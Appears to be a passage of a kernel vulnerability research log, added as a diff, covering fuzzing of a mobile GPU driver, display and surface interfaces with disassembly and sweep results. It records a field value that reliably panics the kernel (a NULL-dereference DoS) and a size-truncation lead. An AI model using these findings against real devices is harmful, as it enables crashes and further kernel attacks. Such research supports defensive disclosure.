+| 0x20 | 0 | 0 | ignored |
+| 0x24 | 9 | **-5** | command count, checked |
+| 0x28 | 0xfc | **panic** | render-target id/offset |
+| 0x2c | 0xe4 | 0 | ignored at this offset |
+| 0x30 | 0x18 | 0 | ignored |
+| 0x34 | 0x1c4 | 0 | ignored |
+| 0x38 | 1 | **-5** | checked |
+| 0x3c | 0xb | 0 | ignored |
+
+So the command header is `{0x10: type/size, 0x18: ..., 0x24: count,
+0x28: render target, 0x38: ...}` — the first three are validated, the
+render-target field is not.
+
+### New panic: unchecked render-target lookup
+
+Setting `+0x28` to `0xffffffff` gives a kernel abort at unslid
+`0x80ad24e6` (`artifact: sgx_rttable_153523.panic.ips`), slide
+0x0de00000, `fault_addr = 0x3c`, `r4 = 0`:
+
+```
+0x80ad24d6  ldr  r1, [sp, #0x10]
+0x80ad24dc  ldr  r4, [sp, #0x1c]    ; render-target object, never set
+0x80ad24e6  ldr  r0, [r4, #0x3c]    ; fault, r4 == 0
+0x80ad24e8  ldr  r0, [r0, #0x18]
+0x80ad24ea  bl   0x80ad5e80
+```
+
+The object at `[sp+0x1c]` is only assigned at `0x80ad24b4` when a
+three-way condition holds (`previous == 0 && r4 != 0 &&
+(sl & 0xf00) == 0x500`).  When a command carries a bogus render-target
+id, the loop never sets it, yet the epilogue still dereferences it.  It
+is a plain NULL dereference of a driver-owned pointer — DoS, no
+attacker-controlled value reaches r4 (the lookup returns 0 for the bad
+id).
+
+### Stock reachability
+
+These fields are in the command stream that only the GL driver builds;
+a stock app cannot place `0xffffffff` at `+0x28`.  To turn this into a
+stock-reachable bug the *driver* would have to emit that value, i.e. a
+GL-API-visible state that yields a render-target id the driver has not
+created.  Nothing in the sweep suggests that: the ids are driver-owned
+and bounded by the surfaces it allocated.
+
+Still, the finding corrects the §50 conclusion and gives a working
+oracle: any future fuzzing of this path can now distinguish "rejected"
+(status -5) from "accepted" (0) and from "parser fell over" (panic),
+one submission per process.
+
+
+---
+
+## 52. Command-type dispatch and a size-truncation lead, 2026-11-15
+
+The GL-context command entry point is `0x80ad3064`:
+
+```
+0x80ad3070  ldrh r0, [r5, #0xc]
+0x80ad3076  add.w r0, r1(#-0x80), r0, lsr #8
+0x80ad307a  cmp r0, #3
+0x80ad307c  bls dispatch          ; tbb at 0x80ad3096
+```
+
+so the high byte of the halfword at `cmd+0xc` minus `0x80` selects four
+handlers (types 0x80..0x83); anything else tail-calls the device vtable
+slot `[dev]->0x3ac` (unknown-command path).
+
+Type 0 goes to `0x80ad2e3c`, which bounds the payload at `0x400`
+(`cmp r5,#0x400; bls ok`) and then to the copy at `0x80ad2d90`:
+
+* `r2 <= 3`  -> "vendor payload way too small";
+* type byte `*(cmd + [cmd+0x10]) == 2` requires `r2 == 0x7c`, then copies
+  0x7c bytes from `cmd + [cmd+0x10]` to `dest+0x16c`;
+* type byte == 1 requires `r2 == 0xe4` and calls `0x80ad2140`;
+* anything else -> "unknown command type".
+
+Before that, three sub-ranges are sized and checked through the
+kernel-side helper `0x80aad471` (reached via the stub at `0x80ada678`):
+
+```
+0x80ad30ae  ldrd r0, r1, [r6, #0x14]
+0x80ad30b6  add  r0, r1                 ; 32-bit sum
+0x80ad30ba  uxtah r0, r8, r0            ; r8 = 0xb, **truncates to 16 bits**
+0x80ad30be  ubfx r2, r0, #2, #0x10      ; size = (0xb + (sum & 0xffff)) >> 2
+0x80ad30c4  bl   0x80ada678
+
+0x80ad30cc  ldrd r0, r1, [r6, #0xc]
+0x80ad30d0  add.w r0, r1, r0, lsl #3    ; 32-bit, can wrap
+0x80ad30d6  uxtah r0, r8, r0            ; **truncates to 16 bits**
+0x80ad30da  ubfx r2, r0, #2, #0x10
+0x80ad30e0  bl   0x80ada678
+```
+
+Both size computations drop the high 16 bits of a 32-bit arithmetic
+result before the range check.  If the two 16-bit fields at `r6+0x14`
+and `r6+0x18` are chosen so their sum is a multiple of 0x10000, the
+checked size collapses to `0xb >> 2 = 2` regardless of the real extent.
+Whether that mismatch is later exploitable depends on whether the same
+fields are used untruncated by the copy path in `0x80ad2d90` /
+`0x80ad2140`; that is the next thing to read, and the `out[4]` oracle
+from §51 makes it testable one submission at a time.
+
+
+---
+
+## 53. Resource/RT lookup is bounds-checked; no bypass in the table, 2026-11-15
+
+The lookup that returns the object dereferenced in §51 is
+`0x80ad1f94` → `0x80aba885`:
+
+```
+0x80aba884  ldr r0, [r0, #0x28]      ; table
+0x80aba886  ldr r3, [r0, #0x14]      ; count
+0x80aba888  cmp r3, r1               ; id
+0x80aba88a  bls  -> return 0 (NULL)
+0x80aba88c  ldr r0, [r0, #0x10]      ; array
+0x80aba88e  ldr r0, [r0, r1, lsl #2] ; array[id]
+```
+
+so the id is bounded by `count`.  The §51 panic happens because the
+*caller* (0x80ad24e6) dereferences the NULL instead of checking it;
+the lookup itself is sound.  A per-process sweep with the `out[4]`
+oracle over the batch header and the command table (0x100..0x13c, one
+process per submission) gives:
+
+* 0x100..0x118: accepted (status 0) — preamble fields the validator
+  does not read;
+* 0x11c..0x13c (the 8-byte command entries): rejected with status
+  **-2** for every entry — the id/flags checks fire;
+* 0x24 (command count), 0x10, 0x18, 0x38: rejected with status -5.
+
+No value produced "accepted with an inconsistent id", and no mutation
+other than 0x28 panicked.  Combined with §51 this says the per-command
+resource/RT path is validated; the only hole found in it is the
+missing NULL check, which is a DoS.
+
+
+---
+
+## 54. Remaining GPU client surfaces are empty; no r/w, 2026-11-15
+
+* **Type-1 (`IOAccelDevice`) selector sweep.**  After the two bring-up
+  calls (`sel 2` → 608-byte device info, `sel 0` → 32 bytes), selectors
+  1..0x40 return `kIOReturnUnsupported` (`0xE00002C7`) for both struct
+  and scalar arity.  The device client exposes exactly the two methods
+  the GL stack uses — there is no hidden allocate/map surface.
+  (`poc/gpu_dev.c`; a second `sel 0` on the same connection kills the
+  caller with SIGSEGV in the userspace stub.)
+* **Extreme GL parameters.**  `glDrawArrays` with 0x10000, 0x10001 and
+  0x7fffffff vertices (VBO of 1024), `glDrawElements` with 0x7fffffff
+  indices, and `glBufferData` with 0x10000000 / 0xffffffff bytes all
+  complete with `glError = 0` and no kernel fault.  The driver clamps or
+  drops the offending values before a hardware command is built.
+  (`poc/gpu_ext.c`.)
+* **Stock-API target churn.**  300 × delete-attached-renderbuffer, 200 ×
+  delete-bound-framebuffer, 100 × shared-RB deletion: no kernel fault,
+  only the expected `GL_INVALID_OPERATION`.  (`poc/gpu_uaf.c`.)
+
+Conclusion for the GPU stack: every client surface reachable from a
+stock sandbox has been swept, its commands are validated at the points
+documented in §49–§53, and the four defects found are missing-NULL
+checks (DoS).  No kernel read/write primitive was obtained.  The
+truncation noted in §52 remains untested because no way was found to
+place the required field pair into a batch from userspace.
+
+
+---
+
+## 55. Exhaustive IOMFB shape scan and IOSurface create fuzz — no r/w, 2026-11-15
+
+### IOMFB method shapes
+
+Brute-forced every selector 0..0x3a over (scalarIn 0..3) × (structIn
+0/4/8/…/0x1000, 31 values) × (scalarOut 0..2) × (structOut
+0/4/8/…/0x1000, 21 values) under the stock profile.  Result: **no
+selector accepts a non-zero structure input or output size**, and the
+only callable-with-zero set is the same nine selectors from §10
+(13, 20, 23, 26, 36, 37, 38, 39, 53) plus selector 5, which returns
+`kIOReturnError` for every shape.  The IOMFB interface is effectively
+closed to a stock app at this build.
+
+### IOSurface create boundary fuzz
+
+Structured randoms of width/height/bytesPerRow/allocSize/pixelFormat/
+elementWidth plus an optional `IOSurfacePlaneInfo` dict, drawn from 32-bit
+boundary constants.  Every combination that mattered was rejected with
+`kIOReturnBadArgument`; the only kernel abort during the run was a
+**jetsam OOM panic** (`memorystatus_jetsam_thread: no victim! available
+pages:205`, `2026-11-15-155901.panic.ips`), i.e. resource exhaustion from
+the fuzzer's own surfaces, not a memory-safety defect.  Deliberate probes
+of `width=0xfffffffe, height=4, bpr=1024` with and without `AllocSize`
+are rejected.  The earlier "accepted huge width" reading was a misread of
+output words for request fields; retested directly and rejected.
+
+Net: the stock-reachable IOSurface create path validates its geometry
+against 32-bit overflow, and no OOB or OOM-independent crash was found.
+
+
